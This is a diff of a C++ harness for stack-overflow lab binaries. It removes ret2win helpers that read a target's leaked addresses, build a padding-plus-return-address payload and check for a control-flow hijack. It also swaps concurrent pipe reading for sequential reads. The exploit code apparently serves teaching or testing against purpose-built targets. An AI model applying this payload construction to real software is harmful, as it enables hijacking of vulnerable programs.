@@ -5,9 +5,7 @@
 #include <cstdio>
 #include <cstdlib>
 #include <cstring>
-#include <iomanip>
 #include <sstream>
-#include <poll.h>
 #include <sys/types.h>
 #include <sys/wait.h>
 #include <unistd.h>
@@ -162,34 +160,13 @@ ProcessResult Harness::run_binary(const string& binary_path,
 
     result.launched = true;
 
-    // Drain both pipes concurrently with poll() to prevent deadlock if either
-    // pipe buffer (~64 KB) fills before the child exits.
-    {
-        struct pollfd fds[2] = {
-            {stdout_pipe[0], POLLIN, 0},
-            {stderr_pipe[0], POLLIN, 0}
-        };
-        while (fds[0].fd != -1 || fds[1].fd != -1) {
-            const int ready = ::poll(fds, 2, -1);
-            if (ready < 0) {
-                if (errno == EINTR) { continue; }
-                break;
-            }
-            for (int i = 0; i < 2; ++i) {
-                if (fds[i].fd == -1) { continue; }
-                if (!(fds[i].revents & (POLLIN | POLLHUP | POLLERR))) { continue; }
-                char buf[4096];
-                const ssize_t n = ::read(fds[i].fd, buf, sizeof(buf));
-                if (n > 0) {
-                    (i == 0 ? result.stdout_text : result.stderr_text)
-                        .append(buf, static_cast<size_t>(n));
-                } else {
-                    ::close(fds[i].fd);
-                    fds[i].fd = -1;
-                }
-            }
-        }
-    }
+    // Read the child's stdout to the end, then its stderr. Our target programs
+    // print only a few short telemetry lines, so reading one pipe fully before
+    // the other is safe and keeps this code easy to follow.
+    result.stdout_text = read_fd_all(stdout_pipe[0]);
+    result.stderr_text = read_fd_all(stderr_pipe[0]);
+    ::close(stdout_pipe[0]);
+    ::close(stderr_pipe[0]);
 
     int wait_status = 0;
     while (::waitpid(pid, &wait_status, 0) < 0) {
@@ -258,82 +235,6 @@ FrameSnapshot Harness::execute_stack_test(const string& binary_path,
     }
 
     return snap;
-}
-
-Ret2WinProbe Harness::probe_ret2win(const string& binary_path) {
-    Ret2WinProbe probe;
-    const ProcessResult proc = run_binary(binary_path, {"--probe"});
-    if (!proc.launched || proc.exit_code != 0) {
-        return probe;
-    }
-
-    const unordered_map<string, string> kv = parse_kv_lines(proc.stdout_text);
-    if (kv.count("MAIN_ADDR")) {
-        probe.main_addr = parse_hex_uintptr(kv.at("MAIN_ADDR"));
-    }
-    if (kv.count("PROC_ADDR")) {
-        probe.proc_addr = parse_hex_uintptr(kv.at("PROC_ADDR"));
-    }
-    if (kv.count("FRAME_RBP")) {
-        probe.frame_rbp = parse_hex_uintptr(kv.at("FRAME_RBP"));
-    }
-    if (kv.count("BUF_ADDR")) {
-        probe.buf_addr = parse_hex_uintptr(kv.at("BUF_ADDR"));
-    }
-    if (kv.count("ORIG_RIP")) {
-        probe.orig_rip = parse_hex_uintptr(kv.at("ORIG_RIP"));
-    }
-    if (kv.count("TARGET_ADDR")) {
-        probe.target_addr = parse_hex_uintptr(kv.at("TARGET_ADDR"));
-    }
-    if (kv.count("RIP_OFFSET")) {
-        probe.rip_offset = parse_decimal_size(kv.at("RIP_OFFSET"));
-    }
-    probe.success = (kv.count("EVENT") && kv.at("EVENT") == "PROBE_COMPLETE" &&
-                     probe.target_addr != 0 && probe.rip_offset > 0);
-    return probe;
-}
-
-Ret2WinResult Harness::run_ret2win_payload(const string& binary_path,
-                                           const string& hex_payload) {
-    Ret2WinResult res;
-    res.input_length = hex_payload.size() / 2;
-
-    const ProcessResult proc = run_binary(binary_path, {"--hex", hex_payload});
-    res.exit_code = proc.exit_code;
-    res.crash_signal = proc.crash_signal;
-    res.raw_output = proc.stdout_text;
-
-    const unordered_map<string, string> kv = parse_kv_lines(proc.stdout_text);
-    if (kv.count("INPUT_LEN")) {
-        res.input_length = parse_decimal_size(kv.at("INPUT_LEN"));
-    }
-    if (kv.count("EVENT")) {
-        const string& ev = kv.at("EVENT");
-        if (ev == "HIJACKED_TO_PRIVILEGED_TARGET") {
-            res.hijacked = true;
-        } else if (ev == "RETURNED_NORMALLY") {
-            res.returned_normally = true;
-        }
-    }
-    return res;
-}
-
-// Packs rip_offset padding bytes followed by Little-Endian 8-byte target_addr.
-string Harness::build_ret2win_hex_payload(size_t rip_offset,
-                                          uintptr_t target_addr,
-                                          uint8_t pad_byte) {
-    ostringstream oss;
-    oss << hex << setfill('0');
-    for (size_t i = 0; i < rip_offset; ++i) {
-        oss << setw(2) << static_cast<unsigned>(pad_byte);
-    }
-    for (size_t i = 0; i < sizeof(uintptr_t); ++i) {
-        const unsigned byte_val =
-            static_cast<unsigned>((target_addr >> (i * 8U)) & 0xFFU);
-        oss << setw(2) << byte_val;
-    }
-    return oss.str();
 }
 
 }  // namespace stackflow
